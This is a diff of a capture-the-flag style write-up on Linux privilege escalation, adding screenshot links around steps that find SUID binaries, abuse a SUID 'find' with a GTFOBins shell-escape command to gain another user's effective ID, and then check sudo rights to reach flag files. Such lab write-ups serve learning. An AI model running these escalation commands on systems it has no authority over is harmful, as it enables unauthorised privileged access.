@@ -125,7 +125,7 @@ We search for files with the SUID bit set (`-perm -4000` or `-perm -u=s`):
 ```bash
 find / -perm -u=s 2>/dev/null
 ```
-![SCAN](screenshots/.png)
+![SCAN](screenshots/permission_check_hudson.png)
 
 Interesting SUID binary binary found:
 ```text
@@ -138,13 +138,13 @@ Checking GTFOBins for `find`: if the binary has the SUID bit set and is owned by
 ```bash
 /usr/bin/find . -exec /bin/sh -p \; -quit
 ```
-
+![SCAN](screenshots/GTFObins_research.png)
 Checking our effective user ID:
 ```bash
 id
 # Output: uid=1001(hudson) gid=1001(hudson) euid=1000(carlos) groups=1001(hudson)
 ```
-
+![SCAN](screenshots/finding_SUID.png)
 We now have **Effective User ID (`euid`) of `carlos`**!
 
 ---
@@ -157,6 +157,7 @@ Now as user `carlos`, we can inspect sudo privileges or explore files inside `/h
    ```bash
    sudo -l
    ```
+   ![SCAN](screenshots/root_privilage_escalation.png)
 2. Locate and read `user.txt` and `root.txt` flags.
 
 ---
